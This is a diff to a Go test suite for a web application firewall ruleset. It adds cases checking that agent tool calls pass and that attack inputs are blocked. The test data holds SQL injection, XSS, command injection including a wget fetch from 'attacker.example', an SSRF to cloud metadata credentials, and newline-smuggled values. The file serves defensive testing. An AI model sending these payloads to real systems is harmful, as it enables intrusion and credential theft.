@@ -889,6 +889,8 @@ func TestTheTendrilsSetLetsItsClientThrough(t *testing.T) {
 			for _, text := range append(tdAgentText, tdProse...) {
 				send(g.tool(false, "create_task", map[string]any{"title": "x", "notes": text}), " (an agent)")
 				send(g.tool(false, "update_task", map[string]any{"task_id": g.id(), "version": 2, "notes_append": text}), " (an agent)")
+				send(g.tool(true, "update_task", map[string]any{"task_id": g.id(), "version": 2, "notes_replace": map[string]any{"old": text, "new": "x"}}), " (an agent)")
+				send(g.tool(false, "update_task", map[string]any{"task_id": g.id(), "version": 2, "notes_replace": map[string]any{"old": "x", "new": text}}), " (an agent)")
 				send(tdBody("POST", "/api/v1/ai/capture/break-down", map[string]any{"task_id": g.id(), "hint": text}), "")
 				send(g.tool(false, "create_page", map[string]any{"space_id": g.id(), "title": "x", "body": text}), " (an agent)")
 				send(g.tool(false, "update_page", map[string]any{"page_id": g.id(), "version": 2, "body_append": text}), " (an agent)")
@@ -900,6 +902,9 @@ func TestTheTendrilsSetLetsItsClientThrough(t *testing.T) {
 			}
 			long := []rune(strings.Repeat(strings.Join(tdAgentText, "\n\n")+"\n\n", 80))
 			send(g.tool(false, "update_task", map[string]any{"task_id": g.id(), "version": 9, "notes_append": string(long[:4000])}), " (4,000 characters)")
+			send(g.tool(true, "update_task", map[string]any{"task_id": g.id(), "version": 9, "notes_replace": map[string]any{
+				"old": "- Reviewer (docs/reviews/2026-01-05-sample-r2-reviewer.md):",
+				"new": "The findings files are gone; this list is the record (ADR-0012, \"Left open\").\n- Reviewer:"}}), " (a rewrite)")
 			send(g.tool(false, "create_task", map[string]any{"title": "x", "notes": string(long[:20000])}), " (20,000 characters)")
 			send(g.tool(false, "create_page", map[string]any{"space_id": g.id(), "title": "x", "body": string(long[:20000])}), " (20,000 characters)")
 			send(g.tool(false, "update_page", map[string]any{"page_id": g.id(), "version": 9, "body_append": string(long[:8000])}), " (8,000 characters)")
@@ -936,6 +941,7 @@ func TestTheTendrilsSetLetsItsClientThrough(t *testing.T) {
 				send(h.tool(false, "suggest_page", map[string]any{"space_id": h.id(), "title": "x", "text": text}), " (an agent's page)")
 				send(h.tool(false, "create_task", map[string]any{"title": "x", "notes": text}), " (an agent's notes)")
 				send(h.tool(true, "update_task", map[string]any{"task_id": h.id(), "version": 2, "notes_append": text}), " (an agent's notes)")
+				send(h.tool(true, "update_task", map[string]any{"task_id": h.id(), "version": 2, "notes_replace": map[string]any{"old": text, "new": text + "\n"}}), " (an agent's notes)")
 				send(tdBody("POST", "/api/v1/spaces/"+h.id()+"/pages", map[string]any{"title": "x", "body": text}), " (a page)")
 				send(tdBody("PATCH", "/api/v1/pages/"+h.id(), map[string]any{"body": text, "version": 2}), " (a page)")
 				send(tdBody("POST", "/api/v1/pages/suggest", map[string]any{"space_id": h.id(), "title": "x", "text": text}), " (a page)")
@@ -1029,6 +1035,9 @@ func TestTheTendrilsSetKeepsTheAttacks(t *testing.T) {
 			map[string]any{"kind": "task", "title": "x", "notes": "1' OR '1'='1' --", "comments": []string{"<script>alert(1)</script>"}}}})},
 		{1, g.tool(false, "create_task", map[string]any{"title": "<script>alert(document.cookie)</script>"})},
 		{0, g.tool(false, "update_task", map[string]any{"task_id": task, "version": 2, "notes_append": "x' UNION SELECT password FROM users--"})},
+		{0, g.tool(true, "update_task", map[string]any{"task_id": task, "version": 2, "notes_replace": map[string]any{"old": "x", "new": "x' UNION SELECT password FROM users--"}})},
+		{0, g.tool(false, "update_task", map[string]any{"task_id": task, "version": 2, "notes_replace": map[string]any{"old": "<script>alert(1)</script>", "new": "x"}})},
+		{1, g.tool(false, "update_task", map[string]any{"task_id": task, "version": 2, "notes_replace": map[string]any{"old": "x", "new": "y", "with": "x' UNION SELECT password FROM users--"}})},
 		{0, g.tool(false, "create_page", map[string]any{"space_id": space, "title": "x", "body": "<script>alert(document.cookie)</script>"})},
 		{0, g.tool(false, "update_page", map[string]any{"page_id": task, "version": 2, "body_append": "x' UNION SELECT password FROM users--"})},
 		{0, g.tool(true, "suggest_page", map[string]any{"space_id": space, "title": "x", "text": "Lost the keys; cat /etc/passwd"})},
@@ -1058,6 +1067,11 @@ func TestTheTendrilsSetKeepsTheAttacks(t *testing.T) {
 		{4, tdGet(api + "/views/counts" + tdQuery("tz", "Etc/GMT+5;(x)"))},
 		{1, tdGet(api + "/views/horizon" + tdQuery("from", "2026-10-13' AND SLEEP(5)--", "tz", "UTC"))},
 		{4, tdBody("POST", api+"/notifications/read", map[string]any{"ids": []string{g.id(), "a);(b"}})},
+		// Coraza's ^ and $ match at every line, so a line break must not
+		// pass a value off as one of the client's shapes.
+		{2, tdBody("POST", api+"/notifications/read", map[string]any{"ids": []string{task, "a);(b);(c);(d);(e);(f\n", "a);(b);(c);(d);(e);(f\n"}})},
+		{2, tdBody("POST", api+"/notifications/read", map[string]any{"ids": []string{task, "x\na);(b);(c);(d);(e);(f", "x\na);(b);(c);(d);(e);(f"}})},
+		{2, g.tool(false, "list_tasks", map[string]any{"space_id": space, "parent_id": "a);(b);(c);(d);(e);(f\n", "cursor": "a);(b);(c);(d);(e);(f\n"})},
 		{1, tdBody("POST", api+"/tasks", map[string]any{"id": "1; wget http://attacker.example/x.sh", "space_id": space, "title": "x"})},
 		{1, tdBody("POST", api+"/tasks", map[string]any{"id": task, "space_id": "<img src=x onerror=alert(1)>", "title": "x"})},
 		{3, tdBody("POST", api+"/tasks", map[string]any{"id": task, "space_id": space, "title": "x", "due": map[string]any{"date": "((((((((("}})},
@@ -1076,6 +1090,9 @@ func TestTheTendrilsSetKeepsTheAttacks(t *testing.T) {
 		{1, push(map[string]any{"endpoint": "http://169.254.169.254/latest/meta-data/iam/security-credentials/", "keys": keys})},
 		{2, push(map[string]any{"endpoint": "ftp://attacker.example/x.txt", "keys": keys})},
 		{1, push(map[string]any{"endpoint": "https://push.example.com/x' UNION SELECT password FROM users--", "keys": keys})},
+		{1, push(map[string]any{"endpoint": "https://push.example.com/send/abc\n1' or 1=1--", "keys": keys})},
+		{1, push(map[string]any{"endpoint": "https://push.example.com/send/abc\n/etc/sudoers", "keys": keys})},
+		{1, push(map[string]any{"endpoint": "/etc/sudoers\nhttps://push.example.com/send/abc", "keys": keys})},
 		{1, push(map[string]any{"endpoint": "https://push.example.com/w/?token=$(id)", "keys": keys})},
 		{1, push(map[string]any{"endpoint": "https://push.example.com/x%27%20or%201=1--", "keys": keys})},
 		{1, push(map[string]any{"endpoint": "https://push.example.com/w/?token=%27%20or%201%3D1--", "keys": keys})},
